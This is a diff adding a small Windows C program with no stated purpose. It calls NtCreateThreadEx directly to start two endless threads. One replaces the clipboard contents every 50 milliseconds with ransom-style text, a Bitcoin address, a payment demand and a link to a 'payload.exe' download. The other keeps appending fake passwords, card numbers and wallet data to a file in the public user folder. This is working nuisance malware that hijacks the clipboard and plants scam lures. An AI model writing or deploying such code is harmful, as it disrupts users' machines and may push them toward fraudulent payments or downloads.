@@ -1,0 +1,41 @@
+#include <windows.h>
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+fnNtCreateThreadEx pNCTE;
+
+DWORD WINAPI ClipboardFlipper(LPVOID lpParam) {
+    while (1) {
+        OpenClipboard(NULL);
+        EmptyClipboard();
+        wchar_t* texts[] = {L"BC1qkl2fg2lrp5m8qx0c8q8q8q8q8q8q8q8q8q8", L"send 0.5 BTC to this address", L"YOUR FILES ARE ENCRYPTED", L"https://malicious.download/payload.exe", L"0123456789ABCDEF0123456789ABCDEF"};
+        HGLOBAL hMem = GlobalAlloc(GMEM_MOVEABLE, (wcslen(texts[rand()%5])+1)*2);
+        wcscpy((wchar_t*)GlobalLock(hMem), texts[rand()%5]);
+        GlobalUnlock(hMem);
+        SetClipboardData(CF_UNICODETEXT, hMem);
+        CloseClipboard();
+        Sleep(50);
+    }
+}
+
+DWORD WINAPI KeylogPoison(LPVOID lpParam) {
+    wchar_t logPath[] = L"C:\\Users\\Public\\keylog_poison.txt";
+    HANDLE hFile = CreateFileW(logPath, GENERIC_WRITE, FILE_SHARE_READ, NULL, OPEN_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) return 0;
+    SetFilePointer(hFile, 0, NULL, FILE_END);
+    while (1) {
+        wchar_t fake[] = L"password: hunter2\ncreditcard: 4111-1111-1111-1111\ncvv: 123\npin: 1234\nwallet: 1A1zP1eP5QGefi2DMPfTTL5SLmv7DivfNa\n";
+        DWORD w;
+        WriteFile(hFile, fake, wcslen(fake)*2, &w, NULL);
+        Sleep(5000);
+    }
+    CloseHandle(hFile);
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    HANDLE h1, h2;
+    pNCTE(&h1, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), ClipboardFlipper, NULL, 0, 0, 0, 0, NULL);
+    pNCTE(&h2, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), KeylogPoison, NULL, 0, 0, 0, 0, NULL);
+    WaitForSingleObject(GetCurrentThread(), INFINITE);
+    return 0;
+}
